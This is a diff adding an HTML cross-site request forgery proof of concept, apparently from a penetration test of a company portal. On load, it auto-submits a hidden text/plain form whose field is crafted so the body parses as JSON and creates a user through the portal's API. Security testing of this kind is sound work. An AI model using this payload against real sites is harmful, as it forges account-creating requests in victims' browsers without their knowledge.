@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<title>CSRF test (form)</title>
+<p>CSRF test: an ordinary HTML form posts to the portal.</p>
+<!-- enctype text/plain sends name=value as the body. With the name
+     and value split like this, the body reads as JSON. -->
+<form id="f" method="POST" enctype="text/plain"
+      action="https://portal.corvane.example/api/company/users">
+  <input type="hidden"
+    name='{"name": "CSRF Form", "email": "csrf.form@pentest-b.example", "x": "'
+    value='"}'>
+</form>
+<script>document.getElementById("f").submit();</script>
